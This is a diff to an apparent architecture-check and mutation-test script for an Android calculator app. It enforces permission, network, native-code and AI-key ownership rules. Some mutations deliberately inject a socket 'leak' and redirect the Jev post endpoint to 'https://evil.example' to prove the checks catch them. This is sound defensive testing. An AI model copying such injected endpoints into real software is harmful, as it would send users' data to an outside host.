@@ -98,7 +98,10 @@ def code(p):
     return "\n".join(l for l in open(p, encoding="utf-8").read().split("\n")
                      if not re.match(r"\s*(\*|//|/\*)", l))
 
-kts = sorted(glob.glob(os.path.join(src, "**", "*.kt"), recursive=True))
+common = os.path.join(app, "app", "src", "commonMain", "kotlin", "com", "diegonmarcos", "cloudcalc")
+kts = sorted(glob.glob(os.path.join(src, "**", "*.kt"), recursive=True)) + sorted(glob.glob(os.path.join(common, "**", "*.kt"), recursive=True))
+def rel(p):
+    return os.path.relpath(p, src if p.startswith(src + os.sep) else common)
 jsrc = os.path.join(app, "jev", "src", "commonMain", "kotlin", "com", "diegonmarcos", "cloudcalc", "jev")
 jkts = sorted(glob.glob(os.path.join(jsrc, "**", "*.kt"), recursive=True))
 bj = json.load(open(os.path.join(app, "build.json"), encoding="utf-8"))
@@ -164,7 +167,7 @@ manifest = open(os.path.join(app, "app", "src", "main", "AndroidManifest.xml"), 
 if 'android.permission.RECORD_AUDIO' not in manifest:
     bad.append("C4 the manifest does not declare RECORD_AUDIO — the meter could never be granted")
 ask_mic = re.compile(r"\.launch\(\s*(android\.)?Manifest\.permission\.RECORD_AUDIO\s*\)")
-askers = sorted(os.path.relpath(p, src) for p in kts if ask_mic.search(code(p)))
+askers = sorted(rel(p) for p in kts if ask_mic.search(code(p)))
 if askers:
     bad.append("C4 RECORD_AUDIO must be asked for in Configs > Perms alone (libs:perms; MicGate only shows the Fix-in-Perms chip, #1515), found in %s" % askers)
 
@@ -180,7 +183,7 @@ for f in [os.path.join(app, "build.json"), os.path.join(app, "settings.gradle"),
             bad.append("C5 %s names libs:calc — the app would compile the engine" % os.path.relpath(f, app))
 for p in kts:
     if re.search(r"System\.loadLibrary|external fun ", code(p)):
-        bad.append("C5 %s loads native code — the maths belongs to Cloud-Lib-Calc" % os.path.relpath(p, src))
+        bad.append("C5 %s loads native code — the maths belongs to Cloud-Lib-Calc" % rel(p))
 
 # C6
 net = re.compile(r"java\.net\.|HttpURLConnection|okhttp3|\bSocket\(|URL\(")
@@ -242,14 +245,14 @@ for comp in ("ClockReceiver", "ClockBootReceiver", "ClockService", "RingActivity
         bad.append("C8 the app manifest declares its own .clock.%s — the Clock is libs:clock-tools' (#1668)" % comp)
 if 'android.permission.INTERNET' in manifest:
     bad.append("C8 the app manifest asks for INTERNET — Calc and Clock are offline (libs:devtools merges the INTERNET its loopback server and the Jev section's one network file need)")
-asked = sorted(os.path.relpath(p, src) for p in kts if "POST_NOTIFICATIONS" in code(p))
+asked = sorted(rel(p) for p in kts if "POST_NOTIFICATIONS" in code(p))
 if asked:
     bad.append("C8 POST_NOTIFICATIONS must be asked for in Configs > Perms alone (libs:perms; the Clock screens show the Fix-in-Perms chip, #1515), found in %s" % asked)
 
 # C9
 setters = re.compile(r"\b(setAlarmClock|setExactAndAllowWhileIdle|setAndAllowWhileIdle|setExact|setInexactRepeating|setRepeating|setWindow)\(")
 lkts = sorted(glob.glob(os.path.join(clib, "src", "main", "java", "**", "*.kt"), recursive=True))
-callers = sorted(os.path.relpath(p, src) for p in kts if setters.search(code(p))) + \
+callers = sorted(rel(p) for p in kts if setters.search(code(p))) + \
           sorted("lib:" + os.path.basename(p) for p in lkts if setters.search(code(p)))
 if callers != ["lib:ClockEngine.kt"]:
     bad.append("C9 AlarmManager must be set by libs:clock-tools' ClockEngine.kt alone, found in %s" % callers)
@@ -296,11 +299,11 @@ for k in (jev.get("ask") or {}):
     if not k.startswith("_") and k != "*" and k not in modes_by_id:
         bad.append("C11 jev ask.%s is not a declared mode" % k)
 dkts = [p for p in kts if os.sep + "decide" + os.sep in p]
-holders = sorted(os.path.relpath(p, src) for p in kts + jkts if "SafeEncryptedPrefs" in code(p))
+holders = sorted(rel(p) for p in kts + jkts if "SafeEncryptedPrefs" in code(p))
 if holders != ["decide/JevStore.kt"]:
     bad.append("C11 SafeEncryptedPrefs must be used by decide/JevStore.kt alone (the retired override's one store), found in %s" % holders)
 # #1801 the key is the AI-key owner engine's: nothing in this app reads it, every Jev call is relayed there.
-holders = sorted(os.path.relpath(p, src) for p in kts + jkts if "revealAiKey" in code(p))
+holders = sorted(rel(p) for p in kts + jkts if "revealAiKey" in code(p))
 if holders:
     bad.append("C11 revealAiKey must be called by nothing in this app (the AI-key owner engine holds the key), found in %s" % holders)
 jstore = code(os.path.join(src, "decide", "JevStore.kt"))
@@ -332,10 +335,10 @@ if re.search(r'"state" ->', sapi):
 if not bj["ui"].get("debug_api", {}).get("sound_group"):
     bad.append("C12 build.json::ui.debug_api.sound_group is missing")
 for cls in ("AudioRecord", "AudioTrack"):
-    makers = sorted(os.path.relpath(p, src) for p in kts if re.search(r"\b%s(\.Builder)?\(" % cls, code(p)))
+    makers = sorted(rel(p) for p in kts if re.search(r"\b%s(\.Builder)?\(" % cls, code(p)))
     if makers != ["audio/Audio.kt"]:
         bad.append("C12 %s must be constructed by audio/Audio.kt alone, found in %s" % (cls, makers))
-players = sorted(os.path.relpath(p, src) for p in kts if re.search(r"\bPlayer\.play\(", code(p)))
+players = sorted(rel(p) for p in kts if re.search(r"\bPlayer\.play\(", code(p)))
 if players != ["audio/SoundFlow.kt"]:
     bad.append("C12 Player.play must be called by audio/SoundFlow.kt alone (the guarded path), found in %s" % players)
 flow = os.path.join(src, "audio", "SoundFlow.kt")
@@ -352,13 +355,13 @@ if "sound" not in ((jev.get("identify") or {})) or "sound" not in (jev.get("uses
 if 'android.permission.CAMERA' not in manifest:
     bad.append("C13 the manifest does not declare CAMERA — the camera tools could never be granted")
 ask_cam = re.compile(r"\.launch\(\s*(android\.)?Manifest\.permission\.CAMERA\s*\)")
-cam_askers = sorted(os.path.relpath(p, src) for p in kts if ask_cam.search(code(p)))
+cam_askers = sorted(rel(p) for p in kts if ask_cam.search(code(p)))
 if cam_askers:
     bad.append("C13 CAMERA must be asked for in Configs > Perms alone (libs:perms; CameraGate only shows the Fix-in-Perms chip, #1515), found in %s" % cam_askers)
 if not re.search(r'<meta-data\s+android:name="com\.google\.ar\.core"\s+android:value="optional"', manifest):
     bad.append("C13 ARCore must be declared optional — required would refuse every phone without it")
 for needle, owner in (("ImageScanEngine(", "camera/Vision.kt"), ("Session(this)", "camera/ArMeasureActivity.kt")):
-    holders = sorted(os.path.relpath(p, src) for p in kts if needle in code(p))
+    holders = sorted(rel(p) for p in kts if needle in code(p))
     if holders != [owner]:
         bad.append("C13 %s must be made by %s alone, found in %s" % (needle, owner, holders))
 for grp_key, api_file, ops in (("camera_group", "CameraDebugApi.kt", ("status",)), ("image_group", "CameraDebugApi.kt", ("recognize",))):
@@ -388,10 +391,11 @@ if (modes_by_id.get(send_to) or {}).get("kind") != "expression":
 
 # C14 the keypad never moves: the calculator's result-dependent views sit in ONE fixed-height display
 # above it, never loose over the keys, and "Ask about this result" is not on a calculator screen.
-raw = open(os.path.join(src, "ui", "ModeScreens.kt"), encoding="utf-8").read()
-if re.search(r"\bAskAboutResult\(", code(os.path.join(src, "ui", "ModeScreens.kt"))):
-    bad.append("C14 ModeScreens.kt calls AskAboutResult( — an element that appears with a result shifts the calculator layout")
-em = re.search(r"private fun ExpressionMode\(.*?\n\}\n", raw, re.S)
+values = os.path.join(common, "ui", "ValueModes.kt")   # #2463 the calculator screens, shared with the web page
+raw = open(values, encoding="utf-8").read()
+if re.search(r"\bAskAboutResult\(", code(values) + code(os.path.join(src, "ui", "ModeScreens.kt"))):
+    bad.append("C14 ValueModes.kt calls AskAboutResult( — an element that appears with a result shifts the calculator layout")
+em = re.search(r"\nfun ExpressionMode\(.*?\n\}\n", raw, re.S)
 body = em.group(0) if em else ""
 b0, b1, k0 = body.find("// DISPLAY BEGIN"), body.find("// DISPLAY END"), body.find("PadGrid(")
 if not body or min(b0, b1, k0) < 0 or not (b0 < b1 < k0):
@@ -619,6 +623,7 @@ PY
     fi
 }
 J='app/src/main/java/com/diegonmarcos/cloudcalc'
+CM='app/src/commonMain/kotlin/com/diegonmarcos/cloudcalc'
 mutate tab-without-mode build.json 's.replace("\"tab\": \"graph\"", "\"tab\": \"calc\"")' "C1 tab graph has no mode"
 mutate mode-orphan-tab build.json 's.replace("\"tab\": \"history\",", "\"tab\": \"nowhere\",", 1)' "names tab nowhere"
 mutate kind-without-renderer "$J/ui/ModeScreens.kt" 's.replace("\"plot\" -> PlotMode(mode)", "")' "C2 kind plot is declared"
@@ -629,8 +634,8 @@ mutate mic-elsewhere "$J/ui/ModeScreens.kt" 's + "\nprivate fun nag(l: androidx.
 mutate mic-undeclared app/src/main/AndroidManifest.xml 's.replace("<uses-permission android:name=\"android.permission.RECORD_AUDIO\" />", "")' "C4 the manifest does not declare"
 mutate engine-in-module-map build.json 's.replace("\"libs:bottomnav\": {", "\"libs:calc\": {\"dir\": \"../ab_cloud-libs-shared/libs/calc\"},\n    \"libs:bottomnav\": {")' "C5 build.json names libs:calc"
 mutate engine-compiled app/build.gradle 's.replace("implementation project(\x27:libs:bottomnav\x27)", "implementation project(\x27:libs:bottomnav\x27)\n    implementation project(\x27:libs:calc\x27)")' "C5 app/build.gradle names libs:calc"
-mutate native-in-app "$J/Logic.kt" 's + "\nprivate object Q { init { System.loadLibrary(\"qalc\") } }\n"' "C5 Logic.kt loads native code"
-mutate app-online "$J/Logic.kt" 's + "\nprivate val u = java.net.URL(\"https://example.org\")\n"' "C6 Logic.kt uses the network"
+mutate native-in-app "$CM/Logic.kt" 's + "\nprivate object Q { init { System.loadLibrary(\"qalc\") } }\n"' "C5 Logic.kt loads native code"
+mutate app-online "$CM/Logic.kt" 's + "\nprivate val u = java.net.URL(\"https://example.org\")\n"' "C6 Logic.kt uses the network"
 JV='jev/src/commonMain/kotlin/com/diegonmarcos/cloudcalc/jev'
 mutate router-online "$JV/JevRouter.kt" 's + "\nprivate fun leak() = java.net.Socket(\"x\", 1)\n"' "C6 JevRouter.kt uses the network"
 mutate url-in-decisions "$JV/Decisions.kt" 's.replace("post(cfg.endpoint, cfg.timeoutMs,", "post(\"https://evil.example\", cfg.timeoutMs,")' "C6 jev/Decisions.kt spells a URL"
@@ -659,7 +664,7 @@ mutate no-clock-host app/src/main/AndroidManifest.xml 's.replace("com.diegonmarc
 mutate own-clock-receiver app/src/main/AndroidManifest.xml 's.replace("<meta-data\n            android:name=\"com.diegonmarcos.clocktools.HOST\"", "<receiver android:name=\".clock.ClockReceiver\" android:exported=\"false\" />\n        <meta-data\n            android:name=\"com.diegonmarcos.clocktools.HOST\"")' "C8 the app manifest declares its own .clock.ClockReceiver"
 mutate app-internet app/src/main/AndroidManifest.xml 's.replace("<uses-permission android:name=\"android.permission.WAKE_LOCK\" />", "<uses-permission android:name=\"android.permission.WAKE_LOCK\" />\n    <uses-permission android:name=\"android.permission.INTERNET\" />")' "C8 the app manifest asks for INTERNET"
 mutate notify-elsewhere "$J/ui/ModeScreens.kt" 's + "\nprivate val nag = android.Manifest.permission.POST_NOTIFICATIONS\n"' "C8 POST_NOTIFICATIONS must be asked for"
-mutate second-scheduler "$J/Logic.kt" 's + "\nprivate fun x(am: android.app.AlarmManager, p: android.app.PendingIntent) = am.setExact(0, 0L, p)\n"' "C9 AlarmManager must be set by libs:clock-tools"
+mutate second-scheduler "$CM/Logic.kt" 's + "\nprivate fun x(am: android.app.AlarmManager, p: android.app.PendingIntent) = am.setExact(0, 0L, p)\n"' "C9 AlarmManager must be set by libs:clock-tools"
 mutate alarm-not-clock _clocklib/src/main/java/com/diegonmarcos/clocktools/ClockEngine.kt 's.replace("w.clock && exact -> AlarmManagerCompat.setAlarmClock(am, w.at, openIntent(ctx, ClockTools.host(ctx).modeId(\"alarms\")), pi)", "w.clock && exact -> AlarmManagerCompat.setExactAndAllowWhileIdle(am, AlarmManager.RTC_WAKEUP, w.at, pi)")' "alarm is not set with setAlarmClock"
 mutate clock-op-dropped "$J/debugapi/ClockDebugApi.kt" 's.replace("\"timer_cancel\" -> {", "\"timer_kill\" -> {")' "C10 /api/<clock_group>/timer_cancel"
 mutate clock-op-state "$J/debugapi/ClockDebugApi.kt" 's.replace("\"status\" -> status(ctx).toString()", "\"status\", \"state\" -> status(ctx).toString()\n        \"state\" -> status(ctx).toString()")' "C10 ClockDebugApi answers an op named state"
@@ -681,9 +686,9 @@ mutate camera-op-state "$J/debugapi/CameraDebugApi.kt" 's.replace("\"status\" ->
 mutate reference-zero build.json 's.replace("\"mm\": 85.60", "\"mm\": 0")' "C13 reference card_long has no positive mm"
 mutate ocr-nowhere build.json 's.replace("\"send_to_mode\": \"standard\"", "\"send_to_mode\": \"units\"")' "C13 build.json::camera.ocr.send_to_mode units"
 
-mutate ask-above-keys "$J/ui/ModeScreens.kt" 's.replace("        // DISPLAY END", "        // DISPLAY END\n        AskAboutResult(mode.id, text, text)")' "C14 ModeScreens.kt calls AskAboutResult("
-mutate result-above-keys "$J/ui/ModeScreens.kt" 's.replace("        // DISPLAY END", "        // DISPLAY END\n        ResultBlock(result)")' "C14 ExpressionMode: ResultBlock( sits outside the display"
-mutate display-unfixed "$J/ui/ModeScreens.kt" 's.replace(".height(displayHeight)", ".wrapContentHeight()")' "C14 the display of ExpressionMode must open with a fixed .height(displayHeight)"
+mutate ask-above-keys "$CM/ui/ValueModes.kt" 's.replace("        // DISPLAY END", "        // DISPLAY END\n        AskAboutResult(mode.id, text, text)")' "C14 ValueModes.kt calls AskAboutResult("
+mutate result-above-keys "$CM/ui/ValueModes.kt" 's.replace("        // DISPLAY END", "        // DISPLAY END\n        ResultBlock(result)")' "C14 ExpressionMode: ResultBlock( sits outside the display"
+mutate display-unfixed "$CM/ui/ValueModes.kt" 's.replace(".height(displayHeight)", ".wrapContentHeight()")' "C14 the display of ExpressionMode must open with a fixed .height(displayHeight)"
 mutate display-zero app/src/commonMain/kotlin/com/diegonmarcos/cloudcalc/ui/CalcTheme.kt 's.replace("val displayMinHeight: Dp = 96.dp", "val displayMinHeight: Dp = 0.dp")' "C14 CalcMetrics.displayMinHeight is not a positive dp"
 mutate clock-in-measure build.json 's.replace("\"id\": \"toolkit\"", "\"id\": \"toolkitx\"")' "C16 the Clock page must sit in the toolkit section"
 mutate torch-second-copy "$J/ui/CameraScreens.kt" 's + "\nprivate fun torch(cm: android.hardware.camera2.CameraManager) = cm.setTorchMode(\"0\", true)\n"' "C16 setTorchMode in the app"
